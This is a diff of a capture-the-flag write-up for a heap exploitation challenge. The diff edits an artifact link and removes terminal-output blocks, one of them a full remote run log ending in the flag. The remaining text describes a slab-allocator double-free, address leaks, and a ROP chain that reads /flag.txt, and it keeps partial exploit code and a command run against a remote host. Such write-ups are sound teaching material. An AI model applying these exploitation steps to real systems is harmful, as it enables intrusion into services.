@@ -9,7 +9,7 @@
 ## Challenge Description
 > The target was a menu-driven x86-64 ELF using a custom slab allocator. A stale metadata pointer and double-free behavior allowed overlapping allocations. The overlap was developed into an arbitrary read/write primitive.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/PWN/reliquary)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/PWN/reliquary/reliquary.tar.gz)
 
 ## Triage & Core Vulnerability Summary
 The target was a menu-driven x86-64 ELF using a custom slab allocator. A stale metadata pointer and double-free behavior allowed overlapping allocations. The overlap was developed into an arbitrary read/write primitive. The exploit then leaked PIE and libc addresses, located the active `main` stack frame using `environ`, and overwrote the saved return address with a ROP chain. The chain used `openat`, `read`, and `write` to retrieve `/flag.txt` without requiring `execve`.
@@ -38,11 +38,6 @@ forge(1, b"A")
    forge(16, p64(0) + p64(48))
 ```
 
-*Output (Terminal Output 1):*
-```text
-[1]forge [2]inspect [3]reforge [4]discard [5]leave
-```
-
 - Screenshot: Slab Allocator Disasm (`./evidence/reliquary/02-slab-allocator-disasm.png`)
 
 ### Step 3: Calculate the PIE base.
@@ -52,11 +47,6 @@ Example runtime output from a successful run:
 leak = inspect(0, 48)
    meta_ptr = u64(leak[16:24])
    pie = meta_ptr - 0x40e0
-```
-
-*Output (Step Output):*
-```text
-[+] PIE base: 0x55ad43884000
 ```
 
 - Screenshot: Libc Gadgets Verified (`./evidence/reliquary/03-libc-gadgets-verified.png`)
@@ -70,74 +60,21 @@ read_got = pie + 0x3fb8
    libc.address = read_addr - libc.symbols["read"]
 ```
 
-*Output (Step Output):*
-```text
-[+] read@libc: 0x70ba1f399760
-   [+] libc base: 0x70ba1f285000
-```
-
 - Screenshot: Exploit Primitives Orw (`./evidence/reliquary/04-exploit-primitives-orw.png`)
 
 ### Step 5: Verify arbitrary write.
 The exploit temporarily changed `optind` to `0x13371337`, read it back, and restored the original value:
-
-*Output (Step Output):*
-```text
-[*] Stage 4: Testing arbitrary write
-   [+] Arbitrary write VERIFIED
-```
 
 - Screenshot: Live Output Final Flag (`./evidence/reliquary/05-live-output-final-flag.png`)
 
 ### Step 6: Find and validate the main stack frame.
 The script used `environ`, scanned for the saved `main` return context, and validated the canary and libc return address. Example output:
 
-*Output (Step Output):*
-```text
-[*] Stage 5: Discovering main stack frame
-   [+] Environment pointer: 0x7fff613ada58
-   [*] Candidate: 0x7fff613ad920
-   [*] Return: 0x70ba1f2aed90
-   [*] Canary: 0x091dab96bb83cf00
-   [+] Validated main frame: 0x7fff613ad920
-   [+] Return slot: 0x7fff613ad938
-```
-
 ### Step 7: Use ROP to read the flag file.
 An earlier attempt to read `/flag` returned `-2` (`ENOENT`). Further reads of process metadata confirmed the process command line and filesystem context but did not expose the flag path. A later batched `openat` diagnostic identified `/flag.txt` as the path that opened successfully.
 
 ```bash
 python3 exploit.py REMOTE HOST=20.207.193.56 PORT=9101
-```
-
-*Output (Step Output):*
-```text
-[+] Opening connection to 20.207.193.56 on port 9101: Done
-   [*] Stage 1: Preparing allocator state
-   [*] Stage 2: Leaking PIE
-   [+] PIE base: 0x55ad43884000
-   [*] Stage 3: Leaking libc
-   [+] read@libc: 0x70ba1f399760
-   [+] libc base: 0x70ba1f285000
-   [*] Stage 4: Testing arbitrary write
-   [+] Arbitrary write VERIFIED
-   [*] Stage 5: Discovering main stack frame
-   [+] Environment pointer: 0x7fff613ada58
-   [*] Candidate: 0x7fff613ad920
-   [*] Return: 0x70ba1f2aed90
-   [*] Canary: 0x091dab96bb83cf00
-   [+] Validated main frame: 0x7fff613ad920
-   [+] Return slot: 0x7fff613ad938
-   [*] Stage 6: Reading /flag.txt
-   [*] ROP chain length: 280 bytes
-   [+] Flag-reading chain written
-   [+] Receiving all data: Done (4.02KB)
-   [*] Closed connection to 20.207.193.56 port 9101
-
-   [OUTPUT]
-
-   > the doors close.
-   BYPASS_CTF{sl4b_uaf_d3r1v3d_l34ks_orw_345b817a}
 ```
 
 ## Verified Flag
